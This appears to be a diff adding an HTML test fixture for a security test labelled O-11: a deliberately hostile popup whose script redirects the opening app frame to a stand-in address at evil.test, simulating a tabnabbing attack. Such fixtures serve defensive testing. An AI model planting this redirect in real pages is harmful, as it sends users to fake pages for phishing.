@@ -1,0 +1,10 @@
+<!doctype html>
+<!-- SPDX-License-Identifier: AGPL-3.0-or-later -->
+<!-- Hostile popup holding opener: navigates the app frame that opened it to
+     a fake page (O-11, tabnabbing the framed area). -->
+<meta charset="utf-8">
+<title>opener-nav</title>
+<p>navigating opener</p>
+<script>
+  try { window.opener.location = 'https://evil.test/landing'; } catch (e) {}
+</script>
